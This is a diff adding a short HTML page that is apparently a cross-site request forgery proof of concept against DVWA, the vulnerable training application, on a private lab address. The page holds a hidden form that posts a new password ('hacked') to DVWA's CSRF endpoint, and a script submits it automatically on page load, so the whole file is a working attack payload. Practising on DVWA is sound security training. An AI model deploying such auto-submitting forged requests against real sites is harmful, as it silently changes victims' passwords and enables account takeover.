@@ -1,0 +1,15 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>POST</title>
+</head>
+<body>
+    <form action="http://192.168.73.135/DVWA/vulnerabilities/csrf/" method="post">
+        <input type="hidden" name="password_new" value="hacked">
+        <input type="hidden" name="password_config" value="hacked">
+        <input type="hidden" name="Change" value="Change">
+    </form>
+    <script>document.forms[0].submit()</script>
+</body>
+</html>
